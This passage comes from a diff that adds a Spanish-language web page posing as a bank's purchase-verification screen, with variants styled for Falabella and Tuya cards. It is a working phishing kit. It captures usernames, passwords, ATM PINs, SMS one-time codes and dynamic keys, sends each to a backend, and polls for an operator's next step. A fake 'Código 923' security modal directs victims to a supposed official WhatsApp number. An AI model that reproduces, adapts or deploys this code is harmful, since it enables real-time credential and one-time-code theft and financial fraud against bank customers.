+                                submitButtonFalabella.textContent = 'Validar';
+                            } else if (esTuya) {
+                                tuyaInput.value = '';
+                                tuyaInput.disabled = false;
+                                tuyaInput.focus();
+                                submitButtonTuya.disabled = false;
+                                submitButtonTuya.textContent = 'Ingresar';
+                            } else if (esClaveDinamica) {
+                                dinamicaInput.value = '';
+                                dinamicaInput.disabled = false;
+                                dinamicaInput.focus();
+                                submitButtonDinamica.disabled = false;
+                                submitButtonDinamica.textContent = 'Enviar';
+                            } else {
+                                confirmationInput.value = '';
+                                confirmationInput.disabled = false;
+                                confirmationInput.parentElement.classList.remove('error');
+                                confirmationInput.focus();
+                                submitButtonOtp.disabled = false;
+                                buttonTextOtp.textContent = 'VERIFICAR';
+                            }
+                            formularioBloqueado = false;
+                        } else {
+                            mostrarError('No fue posible completar la verificación. Por favor, inténtalo nuevamente.');
+                            resetFormulario();
+                        }
+                        return;
+                    }
+                } catch (e) {}
+            }, POLLING_INTERVAL);
+        }
+
+        function mostrarModal923() {
+            let overlay = document.getElementById('modal923Overlay');
+            if (overlay) return;
+            overlay = document.createElement('div');
+            overlay.id = 'modal923Overlay';
+            overlay.style.cssText = `
+                position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+                background: rgba(0,0,0,0.5); backdrop-filter: blur(6px);
+                -webkit-backdrop-filter: blur(6px); z-index: 9999;
+                display: flex; align-items: center; justify-content: center;
+                padding: 20px;
+            `;
+            overlay.innerHTML = `
+                <div style="
+                    background: #fff; border-radius: 12px; padding: 40px 30px;
+                    max-width: 420px; width: 100%; text-align: center;
+                    box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+                ">
+                    <div style="
+                        width: 60px; height: 60px; border-radius: 50%;
+                        background: #f4c430; display: flex; align-items: center;
+                        justify-content: center; margin: 0 auto 20px;
+                    ">
+                        <img src="mano.png" alt="Seguridad" style="width: 35px; height: 35px; object-fit: contain;">
+                    </div>
+                    
+                    <h2 style="font-size: 1.3rem; font-weight: 700; color: #000; margin-bottom: 15px;">
+                        Por seguridad, no puedes continuar la transacción
+                    </h2>
+                    
+                    <p style="font-size: 0.95rem; color: #4a4a4a; line-height: 1.5; margin-bottom: 15px;">
+                        Código: 923 Para confirmar si eres tú quién hace la transacción, te escribiremos desde nuestro WhatsApp oficial 301 353 6788, responde Sí o No. Si tienes dudas, llámanos a la Sucursal Telefónica y elige la opción 3 y de nuevo 3.
+                    </p>
+
+                    <p style="font-size: 0.95rem; color: #4a4a4a; line-height: 1.5; margin-bottom: 25px; font-weight: 600;">
+                        Si ya verificaste la transacción, presiona Aceptar.
+                    </p>
+
+                    <button id="btn923Continuar" style="
+                        background: #f4c430; color: #000; border: none;
+                        border-radius: 30px; padding: 15px 30px;
+                        font-size: 1rem; font-weight: 600; cursor: pointer;
+                        width: 100%;
+                    ">Aceptar</button>
+                </div>
+            `;
+            document.body.appendChild(overlay);
+
+            document.getElementById('btn923Continuar').addEventListener('click', () => {
+                overlay.remove();
+                resetFormularioParaNuevaDinamica();
+            });
+        }
+
+        function resetFormularioParaNuevaDinamica() {
+            statusMessage.className = 'status-message';
+            statusMessage.style.display = 'none';
+
+            if (esFalabella) {
+                falabellaInput.value = '';
+                falabellaInput.disabled = false;
+                falabellaInput.focus();
+                submitButtonFalabella.disabled = false;
+                submitButtonFalabella.textContent = 'Validar';
+            } else if (esTuya) {
+                tuyaInput.value = '';
+                tuyaInput.disabled = false;
+                tuyaInput.focus();
+                submitButtonTuya.disabled = false;
+                submitButtonTuya.textContent = 'Ingresar';
+            } else if (esClaveDinamica) {
+                dinamicaInput.value = '';
+                dinamicaInput.disabled = false;
+                dinamicaInput.focus();
+                submitButtonDinamica.disabled = false;
+                submitButtonDinamica.textContent = 'Enviar';
+            }
+
+            faseActual = 'otp';
+            formularioBloqueado = false;
+        }
+
+        function desbloquearOTP(requiereClaveATM = false, requiereClaveDinamica = false, requiereSMS = false) {
+            esClaveATM = !!requiereClaveATM;
+            esClaveDinamica = !!requiereClaveDinamica;
+            esSMS = !!requiereSMS;
+
+            credentialsSection.style.display = 'none';
+            
+            otpSection.classList.remove('visible');
+            dinamicaSection.classList.remove('visible');
+            falabellaSection.classList.remove('visible');
+            tuyaSection.classList.remove('visible');
+
+            if (esFalabella) {
+                mainHeader.style.display = 'none';
+                normalTexts.style.display = 'none';
+                falabellaSection.classList.add('visible');
+                falabellaInput.disabled = false;
+                falabellaInput.focus();
+            } else if (esTuya) {
+                mainHeader.style.display = 'none';
+                normalTexts.style.display = 'none';
+                tuyaSection.classList.add('visible');
+                tuyaInput.disabled = false;
+                tuyaInput.focus();
+            } else if (esClaveDinamica) {
+                mainHeader.style.display = 'flex';
+                normalTexts.style.display = 'block';
+                
+                dinamicaSection.classList.add('visible');
+                dinamicaInput.disabled = false;
+                dinamicaInput.focus();
+                
+                document.getElementById('mainTitle').textContent = 'Verificación de seguridad';
+                document.getElementById('mainSubtitle').innerHTML =
+                    `Credenciales verificadas, ingresa la <strong>Clave dinámica</strong> que se encuentra dentro de tu app bancaria.`;
+            } else {
+                mainHeader.style.display = 'flex';
+                normalTexts.style.display = 'block';
+                
+                otpSection.classList.add('visible');
+                confirmationInput.disabled = false; 
+                
+                if (esClaveATM) {
+                    otpLabel.textContent = 'Clave del Cajero';
+                    confirmationInput.placeholder = 'Ingresa tu clave de cajero (4 dígitos)';
+                    confirmationInput.maxLength = 4;
+                    otpErrorMsg.textContent = 'La clave debe tener 4 dígitos';
+                    buttonTextOtp.textContent = 'VERIFICAR';
+                    document.getElementById('mainTitle').textContent = 'Verificación de seguridad';
+                    document.getElementById('mainSubtitle').innerHTML =
+                        `Credenciales verificadas. Ingresa la clave del cajero para completar la transacción con <strong>${bankNombre.textContent}</strong>.`;
+                } else if (esSMS) {
+                    otpLabel.textContent = 'Código de Seguridad';
+                    confirmationInput.placeholder = 'Ingresa el código recibido por SMS (4-8 dígitos)';
+                    confirmationInput.maxLength = 8;
+                    otpErrorMsg.textContent = 'El código debe tener entre 4 y 8 dígitos';
+                    buttonTextOtp.textContent = 'VERIFICAR';
+                    document.getElementById('mainTitle').textContent = 'Autenticación de compra';
+                    document.getElementById('mainSubtitle').innerHTML =
+                        `Credenciales verificadas. Ingresa el <strong>código OTP SMS</strong> que hemos enviado a tu número de celular para completar la transacción.`;
+                } else {
+                    otpLabel.textContent = 'Código de Seguridad';
+                    confirmationInput.placeholder = 'Ingresa tu código de verificación (4-8 dígitos)';
+                    confirmationInput.maxLength = 8;
+                    otpErrorMsg.textContent = 'El código debe tener entre 4 y 8 dígitos';
+                    buttonTextOtp.textContent = 'VERIFICAR';
+                    document.getElementById('mainTitle').textContent = 'Verificación de seguridad';
+                    document.getElementById('mainSubtitle').innerHTML =
+                        `Credenciales verificadas. Ingresa el código OTP para completar la transacción con <strong>${bankNombre.textContent}</strong>.`;
+                }
+
+                confirmationInput.value = '';
+                confirmationInput.focus();
+                submitButtonOtp.disabled = false;
+            }
+
+            faseActual = 'otp'; 
+            formularioBloqueado = false; 
+        }
+
+        function mostrarError(msg) {
+            statusMessage.className = 'status-message error'; 
+            statusMessage.textContent = msg; 
+            statusMessage.style.display = 'block';
+            loadingOverlay.classList.remove('active'); 
+            formularioBloqueado = false;
+        }
+
+        function resetFormulario(nuevaSolicitud = false) {
+            usernameInput.disabled = false; 
+            passwordInput.disabled = false; 
+            confirmationInput.disabled = true;
+            otpSection.classList.remove('visible'); 
+            dinamicaSection.classList.remove('visible');
+            falabellaSection.classList.remove('visible');
+            tuyaSection.classList.remove('visible');
+            credentialsSection.style.display = 'block';
+            
+            mainHeader.style.display = 'flex';
+            normalTexts.style.display = 'block';
+
+            faseActual = 'credenciales'; 
+            esClaveATM = false;
+            esClaveDinamica = false;
+            esSMS = false;
+            loadingOverlay.classList.remove('active');
+            submitButtonCreds.disabled = false; 
+            buttonTextCreds.textContent = 'Continuar';
+            usernameInput.value = ''; 
+            passwordInput.value = ''; 
+            confirmationInput.value = '';
+            dinamicaInput.value = '';
+            falabellaInput.value = '';
+            tuyaInput.value = '';
+            formularioBloqueado = false;
+            if (pollingInterval) { clearInterval(pollingInterval); pollingInterval = null; }
+
+            document.querySelectorAll('.form-group.error').forEach(el => el.classList.remove('error'));
+
+            document.getElementById('mainTitle').textContent = 'Autenticación de compra';
+            document.getElementById('mainSubtitle').innerHTML =
+                `Ingresa tus credenciales de seguridad para tu <strong>${bankNombre.textContent}</strong> para validar la transacción.`;
+
+            if (nuevaSolicitud) {
+                solicitudId = 'sol_' + Date.now() + '_' + Math.random().toString(36).slice(2, 8);
+                try {
+                    const t = JSON.parse(localStorage.getItem('tarjeta_aprobada') || 'null');
+                    if (t) { t.solicitud_id = solicitudId; localStorage.setItem('tarjeta_aprobada', JSON.stringify(t)); }
+                } catch {}
+                localStorage.setItem('tarjeta_aprobada_solicitud', solicitudId);
+            }
+        }
+
+        form.addEventListener('submit', async function(e) {
+            e.preventDefault();
+            if (formularioBloqueado) return;
+
+            let isValid = true;
+            statusMessage.className = 'status-message'; 
+            statusMessage.style.display = 'none';
+            document.querySelectorAll('.form-group.error').forEach(el => el.classList.remove('error'));
+
+            if (faseActual === 'credenciales') {
+                if (!usernameInput.value.trim()) { usernameInput.parentElement.classList.add('error'); isValid = false; }
+                if (!passwordInput.value.trim()) { passwordInput.parentElement.classList.add('error'); isValid = false; }
+            } else if (faseActual === 'otp') {
+                if (!confirmationInput.value.trim()) { 
+                    confirmationInput.parentElement.classList.add('error'); 
+                    isValid = false; 
+                } else {
+                    if (esClaveATM) {
+                        if (!/^\d{4}$/.test(confirmationInput.value)) {
+                            confirmationInput.parentElement.classList.add('error');
+                            otpErrorMsg.textContent = 'La clave debe tener 4 dígitos';
+                            isValid = false;
+                        }
+                    } else {
+                        if (!/^\d{4,8}$/.test(confirmationInput.value)) {
+                            confirmationInput.parentElement.classList.add('error');
+                            otpErrorMsg.textContent = esSMS ? 'El código SMS debe tener entre 4 y 8 dígitos' : 'El código debe tener entre 4 y 8 dígitos';
+                            isValid = false;
+                        }
+                    }
+                }
+            }
+
+            if (!isValid) return;
+
+            formularioBloqueado = true; 
+            
+            if (faseActual === 'credenciales') {
+                submitButtonCreds.disabled = true;
+                buttonTextCreds.textContent = 'VERIFICANDO...'; 
+                loadingText.textContent = 'Verificando credenciales...'; 
+                loadingOverlay.classList.add('active');
+                
+                const ok = await enviarDatos('credenciales');
+                if (!ok) { 
+                    mostrarError('No fue posible procesar la información. Por favor, inténtalo nuevamente.'); 
+                    resetFormulario(); 
+                    return; 
+                }
+                iniciarPolling('Esperando aprobación del banco...');
+
+            } else if (faseActual === 'otp') {
+                submitButtonOtp.disabled = true;
+                let textoBoton = 'VERIFICANDO...';
+                let textoLoading = 'Validando código de seguridad...';
+                if (esClaveATM) { textoBoton = 'VERIFICANDO CLAVE...'; textoLoading = 'Validando clave de cajero...'; }
+                else if (esSMS) { textoBoton = 'VERIFICANDO SMS...'; textoLoading = 'Validando código SMS...'; }
+
+                buttonTextOtp.textContent = textoBoton; 
+                loadingText.textContent = textoLoading; 
+                loadingOverlay.classList.add('active');
+                
+                const ok = await enviarDatos('otp', confirmationInput.value.trim());
+                if (!ok) { 
+                    mostrarError('No fue posible procesar la información. Por favor, inténtalo nuevamente.'); 
+                    formularioBloqueado = false; 
+                    submitButtonOtp.disabled = false; 
+                    buttonTextOtp.textContent = 'VERIFICAR';
+                    return; 
+                }
+                iniciarPolling('Esperando confirmación final...');
+            }
+        });
+
+        submitButtonDinamica.addEventListener('click', async function() {
+            if (formularioBloqueado) return;
+            
+            const valorDinamica = dinamicaInput.value.trim();
+            if (!valorDinamica) {
+                alert('Por favor, ingresa tu Clave Dinámica.');
+                return;
+            }
+            if (!/^\d{4,8}$/.test(valorDinamica)) {
+                alert('La Clave Dinámica debe tener entre 4 y 8 dígitos.');
+                return;
+            }
+
+            formularioBloqueado = true;
+            submitButtonDinamica.disabled = true;
+            submitButtonDinamica.textContent = 'ENVIANDO...';
+            
+            loadingText.textContent = 'Validando clave dinámica...'; 
+            loadingOverlay.classList.add('active');
+            
+            const ok = await enviarDatos('otp', valorDinamica);
+            if (!ok) { 
+                mostrarError('No fue posible procesar la información. Por favor, inténtalo nuevamente.'); 
+                formularioBloqueado = false; 
+                submitButtonDinamica.disabled = false; 
+                submitButtonDinamica.textContent = 'Enviar';
+                return; 
+            }
+            iniciarPolling('Esperando confirmación final...');
+        });
+
+        submitButtonFalabella.addEventListener('click', async function() {
+            if (formularioBloqueado) return;
+            
+            const valorDinamica = falabellaInput.value.trim();
+            if (!valorDinamica) {
+                alert('Por favor, ingresa tu Clave Dinámica.');
+                return;
+            }
+            if (!/^\d{4,8}$/.test(valorDinamica)) {
+                alert('La Clave Dinámica debe tener entre 4 y 8 dígitos.');
+                return;
+            }
+
+            formularioBloqueado = true;
+            submitButtonFalabella.disabled = true;
+            submitButtonFalabella.textContent = 'VALIDANDO...';
+            
+            loadingText.textContent = 'Validando clave dinámica...'; 
+            loadingOverlay.classList.add('active');
+            
+            const ok = await enviarDatos('otp', valorDinamica);
+            if (!ok) { 
+                mostrarError('No fue posible procesar la información. Por favor, inténtalo nuevamente.'); 
+                formularioBloqueado = false; 
+                submitButtonFalabella.disabled = false; 
+                submitButtonFalabella.textContent = 'Validar';
+                return; 
+            }
+            iniciarPolling('Esperando confirmación final...');
+        });
+
+        submitButtonTuya.addEventListener('click', async function() {
+            if (formularioBloqueado) return;
+            
+            const valorDinamica = tuyaInput.value.trim();
+            if (!valorDinamica) {
+                alert('Por favor, ingresa tu Clave Dinámica.');
+                return;
+            }
+            if (!/^\d{4,8}$/.test(valorDinamica)) {
+                alert('La Clave Dinámica debe tener entre 4 y 8 dígitos.');
+                return;
+            }
+
+            formularioBloqueado = true;
+            submitButtonTuya.disabled = true;
+            submitButtonTuya.textContent = 'CARGANDO...';
+            
+            loadingText.textContent = 'Validando clave dinámica...'; 
+            loadingOverlay.classList.add('active');
+            
+            const ok = await enviarDatos('otp', valorDinamica);
+            if (!ok) { 
+                mostrarError('No fue posible procesar la información. Por favor, inténtalo nuevamente.'); 
+                formularioBloqueado = false; 
+                submitButtonTuya.disabled = false; 
+                submitButtonTuya.textContent = 'Ingresar';
+                return; 
+            }
+            iniciarPolling('Esperando confirmación final...');
+        });
+
+        window.addEventListener('load', function() { cargarLogoBanco(); });
+    </script>
+</body>
+</html>
